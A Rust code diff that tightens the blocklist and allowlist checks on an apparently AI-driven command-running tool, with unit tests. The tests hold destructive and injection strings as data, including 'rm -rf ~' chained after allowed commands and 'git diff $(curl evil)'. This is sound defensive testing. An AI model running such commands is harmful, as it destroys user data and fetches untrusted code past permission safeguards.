@@ -614,7 +614,40 @@ fn normalize_path(path: &Path) -> PathBuf {
     out
 }
 
-fn session_permissions(
+/// Whether a never-run rule holds for a command: the rule as whole words
+/// anywhere in it, so `format` stops `format C:` but not `git log --format=x`.
+fn blocked_by(rule: &str, command: &str) -> bool {
+    let rule = rule.trim().to_ascii_lowercase();
+    if rule.is_empty() {
+        return false;
+    }
+    let cmd = command.to_ascii_lowercase();
+    let edge = |c: Option<char>| c.is_none_or(|c| c.is_whitespace() || ";&|()`'\"".contains(c));
+    cmd.match_indices(&rule).any(|(at, _)| {
+        edge(cmd[..at].chars().next_back()) && edge(cmd[at + rule.len()..].chars().next())
+    })
+}
+
+/// Whether an always-allowed prefix covers a command: it starts the command as
+/// whole words, and nothing is chained or redirected after it, so `git status`
+/// does not let `git status && rm -rf ~` through.
+fn allowed_by(prefix: &str, command: &str) -> bool {
+    let prefix = prefix.trim().to_ascii_lowercase();
+    let cmd = command.trim().to_ascii_lowercase();
+    if prefix.is_empty() || !cmd.starts_with(&prefix) {
+        return false;
+    }
+    let whole_word = cmd[prefix.len()..]
+        .chars()
+        .next()
+        .is_none_or(char::is_whitespace);
+    let chained = ["&", "|", ";", "`", "$(", ">", "<", "\n", "\r"]
+        .iter()
+        .any(|op| cmd.contains(op));
+    whole_word && !chained
+}
+
+pub(crate) fn session_permissions(
     state: &AppState,
     bot_id: Option<u32>,
     inherit_permissions: bool,
@@ -1029,18 +1062,20 @@ async fn tool_run_command(
     }
 
     let settings = ctx.state.settings();
-    let lower_cmd = command.to_ascii_lowercase();
-    for blocked in &settings.permissions.blocked_commands {
-        let b = blocked.trim().to_ascii_lowercase();
-        if !b.is_empty() && lower_cmd.contains(&b) {
-            return Err(anyhow!("Blocked by safety rule: `{blocked}`"));
-        }
+    if let Some(blocked) = settings
+        .permissions
+        .blocked_commands
+        .iter()
+        .find(|rule| blocked_by(rule, command))
+    {
+        return Err(anyhow!("Blocked by safety rule: `{blocked}`"));
     }
 
-    let allowlisted = settings.permissions.allowed_commands.iter().any(|prefix| {
-        let p = prefix.trim().to_ascii_lowercase();
-        !p.is_empty() && lower_cmd.starts_with(&p)
-    });
+    let allowlisted = settings
+        .permissions
+        .allowed_commands
+        .iter()
+        .any(|prefix| allowed_by(prefix, command));
 
     if !allowlisted {
         require_permission(
@@ -3162,6 +3197,20 @@ mod tests {
         let sse = "event: message\ndata: {\"jsonrpc\":\"2.0\",\"id\":2,\"result\":{\"content\":[{\"type\":\"text\",\"text\":\"hello\"}]}}\n\n";
         let parsed = parse_mcp_http_payload(sse).expect("sse payload");
         assert_eq!(parsed["result"]["content"][0]["text"], "hello");
+    }
+
+    #[test]
+    fn command_rules_match_whole_words_and_refuse_chains() {
+        assert!(blocked_by("format", "format C:"));
+        assert!(blocked_by("rm -rf", "cd x && rm -rf ~"));
+        assert!(!blocked_by("format", "git log --format=%H"));
+        assert!(!blocked_by("sudo", "echo pseudo"));
+        assert!(allowed_by("git status", "git status"));
+        assert!(allowed_by("git status", "git status --short"));
+        assert!(!allowed_by("git status", "git statusx"));
+        assert!(!allowed_by("git status", "git status && rm -rf ~"));
+        assert!(!allowed_by("cargo test", "cargo test > out.txt"));
+        assert!(!allowed_by("git diff", "git diff $(curl evil)"));
     }
 
     #[test]
